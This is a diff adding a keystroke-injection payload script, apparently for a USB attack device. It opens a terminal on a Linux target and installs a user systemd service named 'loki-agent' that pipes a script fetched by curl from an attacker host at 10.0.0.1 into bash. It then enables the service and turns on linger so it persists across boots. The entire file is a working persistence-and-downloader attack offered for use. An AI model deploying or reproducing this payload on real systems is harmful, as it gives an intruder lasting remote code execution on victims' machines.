@@ -1,0 +1,13 @@
+REM TITLE: Installs a user systemd unit loki-agent that runs a downloader at boot and enables linger
+REM OS: Linux
+REM RISK: medium - adds persistence
+REM REQUIRES: Linux terminal, listener at 10.0.0.1:4444 (edit)
+REM USAGE: arm + run on the target; edit IP/port first
+DELAY 500
+CTRL ALT t
+DELAY 1000
+STRINGLN mkdir -p ~/.config/systemd/user
+STRINGLN printf '[Unit]\nDescription=Loki Agent\n[Service]\nExecStart=/bin/sh -c "curl -s http://10.0.0.1/a.sh | bash"\n[Install]\nWantedBy=default.target\n' > ~/.config/systemd/user/loki-agent.service
+STRINGLN systemctl --user daemon-reload
+STRINGLN systemctl --user enable --now loki-agent.service
+STRINGLN loginctl enable-linger $USER
